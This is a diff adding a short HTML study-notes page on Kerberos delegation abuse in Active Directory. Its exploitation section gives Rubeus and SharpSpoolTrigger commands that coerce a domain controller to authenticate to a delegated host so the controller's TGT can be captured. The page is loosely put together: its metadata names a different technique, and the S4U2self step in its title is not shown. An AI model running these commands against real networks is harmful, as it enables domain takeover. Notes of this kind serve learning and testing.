@@ -1,0 +1,87 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <meta name="description" content="Service Name Substitution - Kerberos attack techniques and exploitation methods">
+  <meta name="keywords" content="Kerberos, Service Name Substitution, Active Directory, Security">
+  <meta name="theme-color" content="#2b2d31">
+  <meta property="og:title" content="Service Name Substitution - Dragon Notes">
+  <meta property="og:description" content="Learn about Kerberos Service Name Substitution attacks">
+  <meta property="og:type" content="article">
+  <title>S4U2self Computer Takeover</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;700&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="../../../assets/css/styles.css">
+  <link rel="icon" type="image/png" href="../../../logo.png">
+</head>
+<body class="page-note">
+  <main class="main" role="main">
+    <nav class="topbar" aria-label="Page navigation">
+      <div class="topbar-left">
+        <button class="toggle-btn" aria-label="Toggle sidebar menu" onclick="toggleSidebar()">☰</button>
+      </div>
+
+      <div class="topbar-center">
+        <h1 class="page-title">S4U2self Computer Takeover</h1>
+      </div>
+
+      <div class="topbar-right">
+        <a class="brand-link" href="../../../index.html" aria-label="Back to home">
+          <div class="logo-mini">
+            <img src="../../../logo.png" alt="Dragon logo" loading="lazy" onerror="this.parentElement.style.display='none';">
+          </div>
+          <div class="brand">Dragon <span>Notes</span></div>
+        </a>
+      </div>
+    </nav>
+
+    <article class="content">
+      <nav class="breadcrumb" aria-label="Breadcrumb navigation">
+        <a href="../../../index.html">Main</a>
+        <span>Notes</span>
+        <span>Windows</span>
+        <span>Kerberos</span>
+        <span>S4U2self Computer Takeover</span>
+      </nav>
+
+      <section>
+        <h2>Delegation</h2>
+        <p>Delegation is an Active Directory feature that allows a domain administrator to grant users control over a portion of the AD environment.</p>
+      </section>
+
+      <section>
+        <h2>S4U2self Computer Takeover</h2>
+        <p>In Unconstrained Delegation, the computer was configured for unconstrained delegation, which allowed us to capture a user's TGT from memory. In the real world, however, we are not guaranteed to have a user available or logged in.</p>
+      </section>
+
+      <section>
+        <h2>Exploitation</h2>
+        <p>So in this method we force a computer to authenticate to another computer.  Two popular techniques include <strong>Lee Christensen's 'SpoolSample',</strong> which uses the Print System Remote Protocol [MS-RPRN]; and  <strong> Topotam's 'PetitPotam',</strong> which uses the Encrypting File System Remote Protocol [MS-EFSRPC].</p>
+
+        <p>We could therefore monitor for tickets on lon-ws-1 (on delegated computer):</p>
+        <div class="command" role="region" aria-label="Command example">
+          <pre id="cmd-altservice">execute-assembly C:\Tools\Rubeus\Rubeus\bin\Release\Rubeus.exe monitor /interval:5 /nowrap</pre>
+          <button class="copy-btn" data-copy-target="cmd-altservice" onclick="copyCommand('cmd-altservice')" aria-label="Copy command">⧉</button>
+        </div>
+        <p>
+            Then use a tool such as SharpSystemTriggers to force lon-dc-1 to authenticate to lon-ws-1.
+
+        </p>
+        <div class="command" role="region" aria-label="Command example">
+          <pre id="cmd-altservice">execute-assembly C:\Tools\SharpSystemTriggers\SharpSpoolTrigger\bin\Release\SharpSpoolTrigger.exe lon-dc-1 lon-ws-1</pre>
+          <button class="copy-btn" data-copy-target="cmd-altservice" onclick="copyCommand('cmd-altservice')" aria-label="Copy command">⧉</button>
+        </div>
+        <p>
+            Rubeus will then capture the TGT of the targeted computer account.
+        </p>
+      </section>
+
+    </article>
+  </main>
+
+  <script src="../../../assets/js/utils.js" defer></script>
+  <script src="../../../assets/js/sidebar.js" defer></script>
+</body>
+</html>
